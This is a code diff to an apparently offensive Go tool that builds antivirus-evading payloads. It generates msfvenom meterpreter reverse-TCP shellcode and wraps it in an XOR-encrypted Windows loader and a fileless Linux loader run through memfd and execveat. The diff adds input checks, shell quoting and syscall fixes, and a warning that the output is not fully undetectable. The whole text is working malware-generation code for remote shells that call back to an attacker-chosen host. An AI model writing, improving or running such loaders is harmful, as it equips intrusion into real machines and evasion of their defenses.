@@ -3,8 +3,10 @@ package evasion
 import (
 	"context"
 	"fmt"
+	"net"
 
 	"github.com/0xP4X/drogonclaw-go/internal/sandbox"
+	"github.com/0xP4X/drogonclaw-go/internal/shellutil"
 )
 
 // GenerateFUDPload generates a msfvenom shellcode payload wrapped in a Go loader
@@ -14,6 +16,12 @@ import (
 //   - "exe"  — Windows x64 meterpreter/reverse_tcp (cross-compiled from Linux)
 //   - "elf"  — Linux x64 meterpreter/reverse_tcp (fileless via memfd_create+fexecve)
 func GenerateFUDPload(ctx context.Context, lhost string, lport int, format string, sb *sandbox.Docker) (string, error) {
+	if net.ParseIP(lhost) == nil && lhost != "localhost" {
+		return "", fmt.Errorf("lhost %q is not a valid IP address or localhost", lhost)
+	}
+	if lport < 1 || lport > 65535 {
+		return "", fmt.Errorf("lport %d is out of range", lport)
+	}
 	switch format {
 	case "exe":
 		return generateWindowsEXE(ctx, lhost, lport, sb)
@@ -29,7 +37,7 @@ func GenerateFUDPload(ctx context.Context, lhost string, lport int, format strin
 // into an anonymous memory-backed fd and executes from there — no file ever touches disk.
 func generateLinuxELF(ctx context.Context, lhost string, lport int, sb *sandbox.Docker) (string, error) {
 	workDir := "/tmp/evasion_elf"
-	if _, err := sb.Execute(ctx, "mkdir -p "+workDir); err != nil {
+	if _, err := sb.Execute(ctx, "mkdir -p "+shellutil.Quote(workDir)); err != nil {
 		return "", fmt.Errorf("failed to create workdir: %v", err)
 	}
 
@@ -37,7 +45,7 @@ func generateLinuxELF(ctx context.Context, lhost string, lport int, sb *sandbox.
 	shellcodePath := workDir + "/shellcode.bin"
 	msfCmd := fmt.Sprintf(
 		"msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=%s LPORT=%d -f raw -o %s 2>&1",
-		lhost, lport, shellcodePath,
+		shellutil.Quote(lhost), lport, shellutil.Quote(shellcodePath),
 	)
 	if out, err := sb.Execute(ctx, msfCmd); err != nil {
 		return "", fmt.Errorf("msfvenom (ELF) failed: %v\nOutput: %s", err, out)
@@ -110,17 +118,21 @@ func main() {
 	f := os.NewFile(fd, "")
 	f.Write(sc)
 
-	// fexecve: execute the memfd as a new process — runs entirely from memory
+	// execveat: execute the memfd as a new process — runs entirely from memory
 	fdPath := []byte("/proc/self/fd/" + itoa(int(fd)) + "\x00")
 	argv0  := []*byte{&fdPath[0], nil}
 	envp   := []*byte{nil}
-	_, _, errno = syscall.Syscall(322, // SYS_execveat
-		fd,
+	_, _, errno = syscall.Syscall6(322, // SYS_execveat
+		uintptr(fd),
 		uintptr(unsafe.Pointer(&[]byte("\x00")[0])),
 		uintptr(unsafe.Pointer(&argv0[0])),
 		uintptr(unsafe.Pointer(&envp[0])),
 		0x1000, // AT_EMPTY_PATH
+		0,
 	)
+	if errno != 0 {
+		os.Exit(1)
+	}
 }
 
 func itoa(n int) string {
@@ -139,9 +151,9 @@ func itoa(n int) string {
 
 	// 5. Init module and build native Linux ELF
 	for _, c := range []string{
-		fmt.Sprintf("cd %s && go mod init elfpayload 2>&1", workDir),
-		fmt.Sprintf("cd %s && GOOS=linux GOARCH=amd64 go build -ldflags='-s -w' -o payload.elf main.go 2>&1", workDir),
-		fmt.Sprintf("chmod +x %s/payload.elf", workDir),
+		fmt.Sprintf("cd %s && go mod init elfpayload 2>&1", shellutil.Quote(workDir)),
+		fmt.Sprintf("cd %s && GOOS=linux GOARCH=amd64 go build -ldflags='-s -w' -o payload.elf main.go 2>&1", shellutil.Quote(workDir)),
+		fmt.Sprintf("chmod +x %s/payload.elf", shellutil.Quote(workDir)),
 	} {
 		if out, err := sb.Execute(ctx, c); err != nil {
 			return "", fmt.Errorf("build step failed: %v\nOutput: %s", err, out)
@@ -160,13 +172,13 @@ func itoa(n int) string {
 // generateWindowsEXE builds an XOR-encrypted Windows meterpreter ELF cross-compiled from Linux.
 func generateWindowsEXE(ctx context.Context, lhost string, lport int, sb *sandbox.Docker) (string, error) {
 	workDir := "/tmp/evasion"
-	if _, err := sb.Execute(ctx, fmt.Sprintf("mkdir -p %s", workDir)); err != nil {
+	if _, err := sb.Execute(ctx, fmt.Sprintf("mkdir -p %s", shellutil.Quote(workDir))); err != nil {
 		return "", fmt.Errorf("failed to create workdir: %v", err)
 	}
 
 	// 1. Generate raw shellcode via msfvenom
 	shellcodePath := fmt.Sprintf("%s/shellcode.bin", workDir)
-	msfCmd := fmt.Sprintf("msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=%s LPORT=%d -f raw -o %s", lhost, lport, shellcodePath)
+	msfCmd := fmt.Sprintf("msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=%s LPORT=%d -f raw -o %s", shellutil.Quote(lhost), lport, shellutil.Quote(shellcodePath))
 	if out, err := sb.Execute(ctx, msfCmd); err != nil {
 		return "", fmt.Errorf("msfvenom failed: %v\nOutput: %s", err, out)
 	}
@@ -260,7 +272,7 @@ func main() {
 
 	// Execute via a direct pointer cast — avoids CreateThread IAT entry
 	type shellcodeFunc func()
-	fn := *(*shellcodeFunc)(unsafe.Pointer(&addr))
+	fn := *(*shellcodeFunc)(unsafe.Pointer(addr))
 	fn()
 }
 `, encHex, keyHex)
@@ -273,8 +285,8 @@ func main() {
 
 	// 6. Initialise a Go module so the build doesn't require a GOPATH
 	initCmds := []string{
-		fmt.Sprintf("cd %s && go mod init fudpayload 2>&1", workDir),
-		fmt.Sprintf("cd %s && go get golang.org/x/sys/windows 2>&1", workDir),
+		fmt.Sprintf("cd %s && go mod init fudpayload 2>&1", shellutil.Quote(workDir)),
+		fmt.Sprintf("cd %s && go get golang.org/x/sys 2>&1", shellutil.Quote(workDir)),
 	}
 	for _, c := range initCmds {
 		if out, err := sb.Execute(ctx, c); err != nil {
@@ -285,17 +297,18 @@ func main() {
 	// 7. Cross-compile for Windows amd64 with stripped symbols and hidden console
 	compileCmd := fmt.Sprintf(
 		`cd %s && GOOS=windows GOARCH=amd64 go build -ldflags="-H windowsgui -s -w" -o payload.exe main.go 2>&1`,
-		workDir,
+		shellutil.Quote(workDir),
 	)
 	if out, err := sb.Execute(ctx, compileCmd); err != nil {
 		return "", fmt.Errorf("compilation failed (is Go installed in the sandbox?): %v\nOutput: %s", err, out)
 	}
 
 	return fmt.Sprintf(
-		"[+] XOR-encrypted FUD payload generated successfully.\n"+
+		"[+] XOR-encrypted Windows loader built (AV-evasion scaffold, not verified against any AV engine).\n"+
 			"[+] Location in sandbox: %s/payload.exe\n"+
 			"[+] Encryption: 32-byte random XOR key, decrypted at runtime in-memory.\n"+
 			"[+] Loader: VirtualAlloc + direct function pointer (no CreateThread IAT entry).\n"+
+			"[!] This is not FUD: XOR + RWX allocation is flagged by most modern EDR. Validate against the real target before use.\n"+
 			"[i] Use download_loot to retrieve it or stage via a Python web server.",
 		workDir,
 	), nil
